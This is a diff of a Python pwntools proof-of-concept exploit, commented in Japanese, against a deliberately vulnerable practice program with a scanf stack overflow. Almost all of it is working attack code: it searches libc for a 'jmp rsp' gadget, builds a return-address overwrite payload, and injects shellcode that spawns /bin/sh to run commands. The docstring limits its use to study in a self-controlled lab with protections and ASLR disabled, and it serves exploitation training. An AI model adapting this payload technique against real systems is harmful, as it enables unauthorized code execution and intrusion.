@@ -1,10 +1,4 @@
-"""exploit.py の段階。"""
-from .common import *  # noqa: F401,F403
-
-from . import marker as stage_marker
-# -*- coding: utf-8 -*-
-"""
-hello_vuln (scanf("%s") のスタックバッファオーバーフロー) に対する PoC エクスプロイト。
+"""hello_vuln (scanf("%s") のスタックバッファオーバーフロー) に対する PoC 攻撃コード（exploit.py の段階）。
 
 戦略:
   - 保護を外してビルドした hello_vuln を対象にする
@@ -19,32 +13,34 @@ hello_vuln (scanf("%s") のスタックバッファオーバーフロー) に対
 
 注意: 学習・検証目的のみ。自分が管理する環境でのみ使用すること。
 """
+from .common import *
+
+from . import marker as stage_marker
 
 
 # ---- 設定 -------------------------------------------------------------
 
 BINARY = "hello_vuln"
-OFFSET = 264            # gdb で特定: buf[256] + 保存RBP[8] = 264 で戻りアドレスに到達
+# OFFSET = 264 は common.OFFSET を共有（buf[256] + 保存 RBP[8]）
 # 起動した /bin/sh に実行させるコマンド(空白禁止 → ${IFS} でスペースを表現)
 CMD = "id;hostname;echo${IFS}PWNED_BY_HELLO_EXPLOIT"
 # ----------------------------------------------------------------------
 
 
-WHITESPACE = b"\t\n\x0b\x0c\r "  # scanf("%s") を止めてしまうバイト
 
 
 def find_jmp_rsp(libc):
     """libc 内の `jmp rsp` ガジェットのうち、アドレスに空白バイトを含まないものを返す。"""
-    needle = asm("jmp rsp")  # ff e4
+    with context.local(arch="amd64", os="linux"):
+        needle = asm("jmp rsp")  # ff e4
     for addr in libc.search(needle):           # 既にリベース済みアドレス
-        if not any(b in WHITESPACE for b in p64(addr)):
+        if not any(b in WS for b in p64(addr)):
             return addr
-    log.error("空白バイトを含まない jmp rsp ガジェットが見つかりませんでした")
+    log.failure("空白バイトを含まない jmp rsp ガジェットが見つかりませんでした")
+    return None
 
 
 def main():
-    elf = ELF(binary(BINARY), checksec=False)
-
     # この題材はアドレスをリークしないので、検証用に ASLR を止めて起動する。
     # aarch64 ホストでは qemu 越しになるため、ヘルパーが `setarch -R` で代用する
     # （実測: ゲストの SP と libc の配置が 3 回とも一致した）。
@@ -53,27 +49,36 @@ def main():
     log.info("libc base = %#x", libc.address)
 
     jmp_rsp = find_jmp_rsp(libc)
+    if jmp_rsp is None:
+        io.close()
+        return False
     log.info("jmp rsp   = %#x", jmp_rsp)
 
     with context.local(arch="amd64", os="linux"):
         shellcode = asm(shellcraft.execve("/bin/sh", ["/bin/sh", "-c", CMD], 0))
 
     # 空白バイトが混じっていないか検査(混じると scanf %s でペイロードが切れる)
-    bad = sorted({b for b in (p64(jmp_rsp) + shellcode) if b in WHITESPACE})
+    bad = sorted({b for b in (p64(jmp_rsp) + shellcode) if b in WS})
     if bad:
-        log.error("ペイロードに空白バイトが含まれています: %r", bad)
+        log.failure("ペイロードに空白バイトが含まれています: %r", bad)
+        io.close()
+        return False
 
     payload = flat_arch(
-        b"A" * OFFSET,   # buf を埋めて保存RBPまで上書き
+        b"A" * OFFSET,   # buf を埋めて保存 RBP まで上書き
         p64(jmp_rsp),    # 戻りアドレス → jmp rsp
         shellcode,       # RSP が指す位置 = ここから実行される
     )
     log.info("payload len = %d", len(payload))
 
-    io.sendline(payload)   # トークン送出(末尾の改行でトークンを終端)
-    io.shutdown("send")    # EOF → while ループ終了 → main が ret → シェルコード起動
-
-    out = io.recvall(timeout=3)
+    try:
+        io.sendline(payload)   # トークン送出(末尾の改行でトークンを終端)
+        io.shutdown("send")    # EOF → while ループ終了 → main が ret → シェルコード起動
+        out = io.recvall(timeout=5)
+    finally:
+        io.close()
+    if not out:
+        log.warning("出力が空（タイムアウトの可能性）")
     # 先頭は buf のエコー(A...)。改行以降が起動したシェルの出力。
     body = out.split(b"\n", 1)[-1].decode(errors="replace").strip()
     log.success("起動した /bin/sh の出力:\n%s", body)
